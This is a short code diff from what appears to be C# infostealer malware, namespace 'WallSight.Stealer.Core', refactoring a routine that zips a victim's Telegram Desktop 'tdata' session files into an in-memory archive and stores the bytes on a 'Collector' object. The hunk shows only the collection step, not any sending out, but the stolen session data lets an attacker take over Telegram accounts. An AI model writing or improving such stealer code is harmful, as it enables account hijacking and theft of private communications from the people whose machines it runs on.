@@ -69,23 +69,19 @@ namespace WallSight.Stealer.Core
                     return;
                 }
 
-                using (var ms = new MemoryStream())
+                using var ms = new MemoryStream();
+                using (var zip = new ZipArchive(ms, ZipArchiveMode.Create, true))
                 {
-                    using (var zip = new ZipArchive(ms, ZipArchiveMode.Create, true))
+                    foreach (string rel in entries)
                     {
-                        foreach (string rel in entries)
-                        {
-                            string full = Path.Combine(tdata, rel);
-                            ZipArchiveEntry entry = zip.CreateEntry(rel, CompressionLevel.Optimal);
-                            using (var entryStream = entry.Open())
-                            using (var fs = File.OpenRead(full))
-                            {
-                                fs.CopyTo(entryStream);
-                            }
-                        }
+                        string full = Path.Combine(tdata, rel);
+                        ZipArchiveEntry entry = zip.CreateEntry(rel, CompressionLevel.Optimal);
+                        using var entryStream = entry.Open();
+                        using var fs = File.OpenRead(full);
+                        fs.CopyTo(entryStream);
                     }
-                    Collector.TelegramSession = Convert.ToBase64String(ms.ToArray());
                 }
+                Collector.TelegramSessionArchive = ms.ToArray();
             }
             catch (Exception ex)
             {
